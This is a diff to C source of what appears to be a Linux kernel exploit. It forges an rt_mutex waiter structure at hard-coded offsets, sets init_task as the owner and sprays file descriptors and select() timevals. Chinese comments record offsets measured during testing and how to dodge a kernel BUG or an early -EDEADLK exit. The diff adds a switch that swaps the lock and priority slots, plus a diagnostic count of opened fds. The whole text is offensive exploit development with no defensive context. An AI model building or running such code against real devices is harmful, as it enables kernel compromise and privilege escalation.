@@ -2510,10 +2510,14 @@ static void stamp_waiter(void)
         *(uint64_t *)(fw + 0x28) = 0;
         *(uint64_t *)(fw + 0x30) = 0;
         *(uint64_t *)(fw + 0x38) = (uint64_t)g_task;   /* waiter.task   */
-        *(uint64_t *)(fw + 0x40) = getenv("G12_PS_LK_SENTINEL")   /* ★A503: 路径哨兵 */
+        /* ★A544: KP1940/1941 实测——链读 waiter->lock 的落点恰好是"我们放 prio 的那个槽"
+         * （WREL=0x08 时是 fs+0x48，WREL=0x10 时是 fs+0x50）。
+         * G12_PS_SWAP=1 ⇒ 把 lk 写到 prio 的槽（0x48），prio 改写到 lock 的槽（0x40）。 */
+        int _sw = getenv("G12_PS_SWAP") && atoi(getenv("G12_PS_SWAP"));
+        *(uint64_t *)(fw + (_sw ? 0x48 : 0x40)) = getenv("G12_PS_LK_SENTINEL")   /* ★A503: 路径哨兵 */
             ? (uint64_t)strtoull(getenv("G12_PS_LK_SENTINEL"), NULL, 0)
             : lk;   /* waiter.lock = mirror */
-        *(uint32_t *)(fw + 0x48) = (uint32_t)(getenv("G12_PS_PRIO") ? atoi(getenv("G12_PS_PRIO")) : 120);
+        *(uint32_t *)(fw + (_sw ? 0x40 : 0x48)) = (uint32_t)(getenv("G12_PS_PRIO") ? atoi(getenv("G12_PS_PRIO")) : 120);
         /* ★A511: 必须等于 task->prio（普通进程 120），否则 +0x174 的 b.ne 会绕过 +0x198 的 w28 清零 ⇒ 必 BUG */
         *(uint64_t *)(fw + 0x50) = getenv("G12_PS_DL")
             ? (uint64_t)strtoull(getenv("G12_PS_DL"), NULL, 0)
@@ -2537,7 +2541,9 @@ static void stamp_waiter(void)
         if (0) (void)(g_text + OFF_INIT_TASK);   /* ★A492: owner 固定 = init_task
                                                               *  必须 >1 且 != top_task(被 boost 的 task)，否则 -EDEADLK 早退 */
         { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
-        { int k; for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break; }
+        { int k, _ok = 0; for (k = 0; k < (int)nfds; k++) { if (open("/dev/null", O_RDONLY) < 0) break; _ok++; }
+          /* ★A543: 诊断 —— 实际打开了多少 fd。写回结果 = 输入 ∩ 就绪；只有 fd 全开才原样保留我们的值 */
+          { char _m[96]; snprintf(_m, sizeof _m, "ps-fds=%d/%ld errno=%d", _ok, (long)nfds, errno); mark(_m); } }
         { long rep = getenv("G12_SPRAY_LOOP") ? strtol(getenv("G12_SPRAY_LOOP"), NULL, 0) : 3; long k2;
           for (k2 = 0; k2 < rep; k2++) {
               struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
